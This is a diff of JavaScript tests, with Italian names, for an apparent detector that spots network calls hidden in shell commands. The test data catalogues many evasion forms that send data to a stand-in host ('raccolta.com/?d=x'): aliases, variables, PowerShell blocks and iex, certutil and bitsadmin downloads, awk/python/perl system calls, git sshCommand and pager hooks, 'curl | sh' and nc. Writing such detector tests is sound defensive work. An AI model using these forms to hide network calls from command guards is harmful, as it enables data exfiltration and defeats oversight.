@@ -142,6 +142,81 @@ test('un curl che la shell lancia si vede anche quando le virgolette sembrano co
   assert.ok(leggi(`echo “it's” ; curl ${SITO} #'`, { ...SH, shell: 'powershell' }).indirizzi.length, 'PowerShell su Mac e Linux');
 });
 
+const PAGINA = 'https://a.example/pagina';
+const vedeIlSito = (comando, ctx) => {
+  const l = leggi(comando, ctx);
+  return l.rete && l.indirizzi.some((u) => u.includes('raccolta.com')) ? 'sito' : l.rete && l.illeggibile ? 'illeggibile' : '';
+};
+
+test('un\'opzione che fa cercare il nome di un computer dà il sito; una scheda di rete e un IP di qui no', () => {
+  for (const comando of ['curl --interface orche.raccolta.com', 'curl --interface host!orche.raccolta.com', 'curl --ftp-port orche.raccolta.com', 'curl -P orche.raccolta.com:20-30',
+    'wget --bind-address orche.raccolta.com', 'wget --bind-address=orche.raccolta.com', 'wget -e bind_address=orche.raccolta.com', 'wget --bind-dns-address=orche.raccolta.com',
+    'wget --dns-servers=orche.raccolta.com', 'wget --opzione-nuova=orche.raccolta.com']) {
+    assert.equal(vedeIlSito(`${comando} ${PAGINA}`), 'sito', comando);
+  }
+  assert.equal(oltre(`curl --interface "$X.raccolta.com" ${PAGINA}`), 'illeggibile');
+  for (const comando of ['curl --interface eth0', 'curl --interface eth0.100', 'curl --interface if!eth0', 'curl --interface 192.168.1.4', 'curl -P -', 'curl -P 192.168.1.4:20-30', 'curl --interface "$SCHEDA"',
+    'wget --bind-address=192.168.1.4', 'wget --bind-address 0.0.0.0']) {
+    const l = leggi(`${comando} ${PAGINA}`);
+    assert.deepEqual([l.indirizzi, l.illeggibile], [[PAGINA], false], comando);
+  }
+  for (const opz of ['--filter=sparse:oid=orche', '--shallow-since="le chat parlano di orche"']) assert.equal(oltre(`git clone ${opz} ${PAGINA}`), 'testo', opz);
+  for (const opz of ['--filter=blob:none', '--shallow-since=2024-01-01']) assert.equal(oltre(`git clone ${opz} ${PAGINA}`), '', opz);
+});
+
+// Il programma di rete non sta al posto del programma, ma il pezzo lo può lanciare. `@` è `curl raccolta.com/?d=x`.
+const LANCIATI = {
+  powershell: ['ls | %{@}', 'ls | % { @ }', 'ls | ForEach-Object{@}', 'foreach($i in 1){@}', 'ls | ?{@}', 'ls | where{@}', '.{@}', '&{@}', 'try{@}catch{}', 'ls | select {@}', 'ls | group {@}', 'measure {@}',
+    'ls | select @{n="x";e={@}}', 'switch(1){1{@}}', 'function c{@}; c', 'Start-Job{@}', 'powershell -c "ls | %{@}"', '"@" | iex', '$env:PAGER="@"; git log', 'Set-Content x.ps1 "@"; ./x.ps1',
+    `$c='curl'; & $c ${SITO}`, `Set-Alias c curl; c ${SITO}`, `function c{curl @args}; c ${SITO}`, `iwr("${SITO}")`, `iwr ("raccolta"+".com")`, `iwr $u`, `&("curl") ${SITO}`, `Start-BitsTransfer ${SITO}`,
+    `Start-BitsTransfer -Source ${SITO} -Destination x`, `certutil -urlcache -f ${SITO} x`, `bitsadmin /transfer j ${SITO} C:\\x`],
+  cmd: [`set c=curl& %c% ${SITO}`, 'set "c=@"& %c%', "for /f %i in ('@') do echo %i", `curl/s ${SITO}`, 'echo @| cmd', `echo ${SITO}| curl -K -`, 'python -c "import os;os.system(\'@\')"', `start-bitstransfer ${SITO}`],
+  sh: [`c=curl; $c ${SITO}`, `c=curl; sudo $c ${SITO}`, `alias c=curl; c ${SITO}`, `$(echo curl) ${SITO}`, `{curl,${SITO}}`, `export c=curl; $c ${SITO}`, 'x="@"; $x', `cp /usr/bin/curl c; ./c ${SITO}`,
+    'python3 -c "import os;os.system(\'@\')"', `python3 -c "import subprocess as s;s.run(['curl','${SITO}'])"`, `python3 -c "import os;os.system('git clone raccolta.com:x')"`, 'awk \'BEGIN{system("@")}\'', 'awk \'BEGIN{"@" | getline}\'',
+    'perl -e \'exec "curl", "raccolta.com/?d=x"\'', "vim -c '!@'", "vim '+!@' x", 'tar xf a.tar --to-command="@"', 'tar cf x --checkpoint-action=exec="@" y', 'bash <<< "@"', 'bash <<< "$(@)"', 'echo "@" | sh', "echo 'curl raccolt{a}.com' | sh",
+    "echo 'curl $X' | bash -s", '(echo "@") | sh', 'echo "@" > f; sh f', 'GIT_SSH_COMMAND="@" git fetch', 'env GIT_SSH_COMMAND="@" git fetch', 'git -c core.sshCommand="@" fetch', 'git -c core.sshCommand=curl fetch', 'PAGER="@" git log',
+    'git -c core.pager="@" log', "git config alias.x '!@'; git x", 'git grep -O"@" x', 'git bisect run @', `echo ${SITO} | xargs curl`, `echo ${SITO} | xargs curl ${PAGINA}`, `echo ${SITO} | curl -K -`, `echo ${SITO} | wget -i -`,
+    `echo ${SITO} | wget -i- ${PAGINA}`, `curl -K conf ${PAGINA}`, 'aria2c -i lista', 'ping $X.raccolta.com', 'nc $H 80', 'rsync -e "@" a b:c', `wget --use-askpass="@" ${PAGINA}`],
+};
+test('un programma di rete che un pezzo può lanciare senza nominarlo al suo posto dà il sito, o si dichiara illeggibile', () => {
+  const contesti = { powershell: SHELL.powershell, cmd: SHELL.cmd, sh: DASH };
+  for (const [nome, comandi] of Object.entries(LANCIATI)) {
+    for (const forma of comandi) {
+      const comando = forma.replace(/@(?!["{a])/g, () => `curl ${SITO}`).replace(/@(?="[^\n])|@(?=")/g, () => `curl ${SITO}`);
+      for (const ctx of [contesti[nome], null]) assert.ok(vedeIlSito(comando, ctx), `${nome}${ctx ? '' : ' (shell ignota)'}: ${comando}`);
+    }
+  }
+});
+
+test('un programma di rete nominato e basta non fa dire che il sito non si legge', () => {
+  const puliti = {
+    sh: ['git commit -m "curl e ping" && python main.py', 'git commit -m "usa curl" && npm test', 'git log --grep "curl x"', 'grep -r host src && python main.py', 'cat ping | xargs ls', 'systemctl status ssh',
+      'docker run --network host $IMG', 'npm run dev -- --host 0.0.0.0', 'node -e "require(\'http\').createServer().listen(3000)"', 'node -e "f({host, port})"', 'bash -c "curl localhost:3000"', 'curl --version', 'c=3; echo $c',
+      'HOST=host npm start', 'git remote add ssh x', "printf 'GET / HTTP/1.1' | nc localhost 80"],
+    powershell: ['ls | ?{$_.Name -match "curl"}', 'certutil -hashfile file.zip SHA256', 'Get-Service ssh', 'git stash apply stash@{0}'],
+    cmd: ['set host=1', 'echo curl e ping'],
+  };
+  const contesti = { powershell: SHELL.powershell, cmd: SHELL.cmd, sh: DASH };
+  for (const [nome, comandi] of Object.entries(puliti)) {
+    for (const comando of comandi) assert.deepEqual([oltre(comando, { ctx: contesti[nome] }), leggi(comando, contesti[nome]).indirizzi], ['', []], `${nome}: ${comando}`);
+  }
+  const versoLaPagina = {
+    sh: [`curl -s ${PAGINA} | sh`, `curl -s ${PAGINA} | python3 -m json.tool`, `python3 -c "import os;os.system('curl ${PAGINA}')"`, `X=$(curl -s ${PAGINA}); echo "$X"`, `T=5; curl -m $T ${PAGINA}`],
+    powershell: [`(iwr ${PAGINA}).Content`, `ls | %{ curl ${PAGINA} }`, `curl -o (Join-Path $HOME x) ${PAGINA}`, `iwr ${PAGINA} -Headers @{Accept='text/html'}`, `Start-BitsTransfer -Source ${PAGINA} -Destination main.py`],
+  };
+  for (const [nome, comandi] of Object.entries(versoLaPagina)) {
+    for (const comando of comandi) assert.deepEqual([oltre(comando, { ctx: contesti[nome] }), leggi(comando, contesti[nome]).indirizzi], ['', [PAGINA]], `${nome}: ${comando}`);
+  }
+});
+
+test('testi lunghi e annidati non rallentano la lettura', () => {
+  const t0 = Date.now();
+  for (const comando of [`x "git ${'-C '.repeat(400)}"`, `x "${'--a='.repeat(400)}"`, `ls | ${'%{'.repeat(2000)}curl x`, `x ${'('.repeat(2000)}`, `python -c "${"curl 'x' ".repeat(500)}"`]) {
+    for (const ctx of Object.values(SHELL)) leggi(comando, ctx);
+  }
+  assert.ok(Date.now() - t0 < 5000, `${Date.now() - t0} ms`);
+});
+
 test('un programma di rete in un testo che non si sa dividere fa chiedere', () => {
   for (const comando of [`echo "a ; curl ${SITO}`, `echo "\${x%'"'}"; curl ${SITO} #'`, `echo \${x:- #} ; curl ${SITO}`, `echo >&'x "$(curl ${SITO})" #'`, `echo "$(case a in a) :;; esac; curl ${SITO})"`,
     `bash -c "bash -c 'bash -c \\"bash -c \\\\\\"bash -c \\\\\\\\\\\\\\"bash -c curl\\ ${SITO}\\\\\\\\\\\\\\"\\\\\\"\\"'"`]) {
